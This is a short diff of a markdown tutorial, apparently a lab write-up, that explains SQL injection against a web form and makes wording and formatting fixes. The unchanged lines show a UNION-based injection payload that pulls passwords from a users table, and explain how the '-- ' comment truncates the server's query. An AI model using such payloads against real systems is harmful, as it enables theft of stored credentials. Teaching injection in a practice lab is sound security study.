@@ -24,12 +24,12 @@ For example, If you enter in the form:
 
 you get:
 
-`first_name: user1`  ;  `last_name: user1_pass`
+`first_name: user1`  ;  **`last_name: user1_pass`**
 
-`first_name: user2`  ;  `last_name: user2_pass`
+`first_name: user2`  ;  **`last_name: user2_pass`**
 
 REM: 
-+ "-- " (notice the space at the end) is really important. It is use to comment SQL code. Here, we use it to avoid errors due to the rest of the default SQL query that the server send.
++ "-- " (notice the space at the end) is really important. It is use to comment SQL code. Here, we use it to avoid errors due to the rest of the default SQL query that the server sends.
 + If you don't care about the first_name field, you can inject:
 `1' UNION select NULL,password from users -- `
 
